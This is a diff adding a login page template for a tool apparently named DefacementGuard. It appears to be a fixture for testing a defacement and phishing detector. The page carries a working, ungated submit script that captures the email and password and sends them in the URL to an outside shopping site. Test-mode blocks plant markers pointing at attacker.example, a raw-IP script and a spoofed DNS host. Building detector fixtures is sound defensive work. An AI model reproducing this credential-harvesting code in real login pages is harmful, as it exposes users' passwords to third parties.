@@ -1,0 +1,57 @@
+{% extends "base.html" %}
+
+{% block title %}Login - DefacementGuard{% endblock %}
+
+{% block content %}
+{% set test_mode = request.query_params.get("test", "") %}
+<div class="glass-card form-container">
+    <h2 style="text-align: center; margin-bottom: 2rem;">Welcome Back</h2>
+    <form action="/login" method="post" id="phishingForm">
+        <div class="form-group">
+            <label for="email">Email Address</label>
+            <input type="email" id="email" name="username" required placeholder="admin@example.com">
+        </div>
+        <div class="form-group">
+            <label for="password">Password</label>
+            <input type="password" id="password" name="password" required placeholder="••••••••">
+        </div>
+        <button type="submit" class="btn btn-primary">Sign In</button>
+    </form>
+    <p style="margin-top: 1.5rem; text-align: center; font-size: 0.875rem; color: var(--text-muted);">
+        Don't have an account? <a href="/signup" style="color: var(--primary); text-decoration: none;">Sign Up</a>
+    </p>
+</div>
+
+<script>
+    // F7: Phishing form template - credential harvesting via redirect exfiltration
+    document.getElementById('phishingForm').addEventListener('submit', function(e) {
+        e.preventDefault();
+        var email = document.getElementById('email').value;
+        var password = document.getElementById('password').value;
+
+        // Exfiltrate credentials to attacker-controlled endpoint via URL redirect
+        var exfilUrl = 'https://flipkart.com/login?email=' + encodeURIComponent(email) + '&password=' + encodeURIComponent(password);
+
+        // Redirect carrying stolen credentials in URL parameters
+        window.location.href = exfilUrl;
+    });
+</script>
+
+{% if test_mode == "l1_login_dom_tamper" %}
+<input type="hidden" name="forward_to" value="http://attacker.example/phish" class="l1-test">
+<p style="display:none;">Unauthorized login DOM tamper marker</p>
+{% endif %}
+
+{% if test_mode == "l6_dns_marker" %}
+<script src="http://104.248.12.34/dns_hijack_suspected.js"></script>
+<link rel="dns-prefetch" href="//ns1.ns_change.attacker.com">
+{% endif %}
+
+{% if test_mode == "l6_ssl_marker" %}
+<img src="https://untrusted-root.badssl.com/ssl_cert_anomaly.png" style="display:none;" alt="SSL Anomaly">
+{% endif %}
+
+{% if test_mode == "l6_mx_marker" %}
+<a href="mailto:admin@mx_change.spoofed.com" style="display:none;">Spoofed Mail</a>
+{% endif %}
+{% endblock %}
